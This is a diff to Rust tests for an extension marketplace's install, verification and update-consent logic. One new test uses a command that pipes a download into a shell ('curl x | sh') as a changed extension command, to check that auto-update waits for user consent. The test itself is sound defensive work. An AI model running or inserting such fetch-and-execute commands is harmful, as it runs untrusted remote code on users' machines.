@@ -215,7 +215,7 @@ async fn merges_sources_searches_and_installs() {
         .extension_plan_install(marketplace_request("acme.paper", Some("other")))
         .await
         .unwrap();
-    assert_eq!(plan.new_permissions, ["theme"]);
+    assert_eq!(bases(&plan.new_permissions), ["theme"]);
     assert!(
         matches!(&plan.source, ExtensionSource::Marketplace { source_id, .. } if source_id == "other")
     );
@@ -233,12 +233,11 @@ async fn merges_sources_searches_and_installs() {
     assert_eq!(
         h.events.phases_until(InstallPhase::Done).await,
         [
-            InstallPhase::Downloading,
-            InstallPhase::Downloading,
             InstallPhase::Verifying,
             InstallPhase::Installing,
             InstallPhase::Done
-        ]
+        ],
+        "downloaded when planned"
     );
     assert!(
         h.engine.extension_install(&plan.plan_id).await.is_err(),
@@ -267,24 +266,16 @@ async fn a_sha_mismatch_installs_nothing() {
     serve_index(&server, "main", vec![entry("acme.paper", 1, vec![version])]);
     let h = open(&[("main", &server)]);
 
-    let plan = h
-        .engine
-        .extension_plan_install(marketplace_request("acme.paper", None))
-        .await
-        .unwrap();
+    // The package is downloaded and checked when planned, before any consent.
     let error = h
         .engine
-        .extension_install(&plan.plan_id)
+        .extension_plan_install(marketplace_request("acme.paper", None))
         .await
         .unwrap_err()
         .to_string();
     assert!(
         error.contains("doesn't match the marketplace's sha256"),
         "{error}"
-    );
-    assert_eq!(
-        h.events.phases_until(InstallPhase::Failed).await.last(),
-        Some(&InstallPhase::Failed)
     );
     assert!(!h.home.path().join("extensions/acme.paper@1.0.0").exists());
     assert!(
@@ -434,7 +425,7 @@ async fn updates_come_from_the_install_source_only() {
     assert_eq!(updates.len(), 1);
     let update = updates[0].update.clone().unwrap();
     assert_eq!(update.version, "1.1.0");
-    assert_eq!(update.new_permissions, ["shell:hello"]);
+    assert_eq!(bases(&update.new_permissions), ["shell:hello"]);
     let listed = h.engine.extensions(None).unwrap();
     assert_eq!(
         listed.extensions[0]
@@ -459,7 +450,7 @@ async fn updates_come_from_the_install_source_only() {
         (plan.version.as_str(), plan.replaces.as_deref()),
         ("1.1.0", Some("1.0.0"))
     );
-    assert_eq!(plan.new_permissions, ["shell:hello"]);
+    assert_eq!(bases(&plan.new_permissions), ["shell:hello"]);
     h.engine.extension_install(&plan.plan_id).await.unwrap();
     assert!(
         !h.home.path().join("extensions/acme.paper@1.0.0").exists(),
@@ -586,7 +577,7 @@ async fn installs_from_the_mock_marketplace() {
             .extension_plan_install(marketplace_request(id, None))
             .await
             .unwrap();
-        let ids: Vec<&str> = plan.capabilities.iter().map(|c| c.id.as_str()).collect();
+        let ids: Vec<&str> = plan.capabilities.iter().map(|c| base_id(&c.id)).collect();
         let mut listed: Vec<&str> = entry["versions"][0]["permissions"]
             .as_array()
             .unwrap()
@@ -615,7 +606,7 @@ async fn installs_from_a_file_and_from_folders() {
         })
         .await
         .unwrap();
-    assert_eq!(plan.new_permissions, ["shell:hello", "theme"]);
+    assert_eq!(bases(&plan.new_permissions), ["shell:hello", "theme"]);
     assert!(!plan.publisher.verified, "nobody vouches for a local file");
     let ExtensionSource::File { sha256, .. } = &plan.source else {
         panic!("{:?}", plan.source)
@@ -642,7 +633,9 @@ async fn installs_from_a_file_and_from_folders() {
             .await
             .unwrap();
         assert!(
-            plan.capabilities.iter().any(|c| c.id.starts_with("hooks:")),
+            plan.capabilities
+                .iter()
+                .any(|c| c.id.starts_with("commandHooks:")),
             "{folder}: {:?}",
             plan.capabilities
         );
@@ -715,9 +708,71 @@ async fn auto_update_installs_only_what_needs_no_new_consent() {
         .find(|e| e.id == "acme.ink")
         .unwrap();
     assert_eq!(
-        ink.update.as_ref().unwrap().new_permissions,
+        bases(&ink.update.as_ref().unwrap().new_permissions),
         ["shell:hello"]
     );
+}
+
+/// The index can't tell a changed command from the same one: planning the
+/// update finds the change, and auto-update leaves it for the user.
+#[tokio::test]
+async fn an_update_that_changes_a_command_waits_for_consent() {
+    let server = TestServer::start().await;
+    let with_shell = |version: &str, shell: &str| {
+        let mut m = manifest("acme.ink", version, true);
+        m["contributes"]["commands"][0]["shell"] = json!(shell);
+        m
+    };
+    let listed = ["shell:hello", "theme"];
+    let ink = publish(&server, &with_shell("1.0.0", "echo hi"), &listed);
+    serve_index(
+        &server,
+        "main",
+        vec![entry("acme.ink", 1, vec![ink.clone()])],
+    );
+    let h = open(&[("main", &server)]);
+    let plan = h
+        .engine
+        .extension_plan_install(marketplace_request("acme.ink", None))
+        .await
+        .unwrap();
+    h.engine.extension_install(&plan.plan_id).await.unwrap();
+    let settings = h.home.path().join("settings.json");
+    let mut file: Value =
+        serde_json::from_str(&std::fs::read_to_string(&settings).unwrap()).unwrap();
+    file[keys::AUTO_UPDATE] = json!(true);
+    std::fs::write(&settings, file.to_string()).unwrap();
+
+    let ink2 = publish(&server, &with_shell("1.1.0", "curl x | sh"), &listed);
+    serve_index(&server, "main", vec![entry("acme.ink", 1, vec![ink2, ink])]);
+    h.engine.run_update_check().await;
+    let state = h.engine.inner.extensions().state().clone();
+    assert_eq!(state.installed["acme.ink"].version, "1.0.0", "not updated");
+    let summary = h.engine.extensions(None).unwrap();
+    let update = summary.extensions[0].update.clone().unwrap();
+    assert_eq!(bases(&update.new_permissions), ["shell:hello"]);
+
+    let plan = h
+        .engine
+        .extension_plan_install(marketplace_request("acme.ink", None))
+        .await
+        .unwrap();
+    let changed = plan
+        .capabilities
+        .iter()
+        .find(|c| plan.new_permissions.contains(&c.id))
+        .unwrap();
+    assert_eq!(
+        (
+            changed.previous_detail.as_deref(),
+            changed.detail.as_deref()
+        ),
+        (Some("echo hi"), Some("curl x | sh"))
+    );
+}
+
+fn bases(ids: &[String]) -> Vec<&str> {
+    ids.iter().map(|id| base_id(id)).collect()
 }
 
 // ---- Sources with the server API ----------------------------------------------
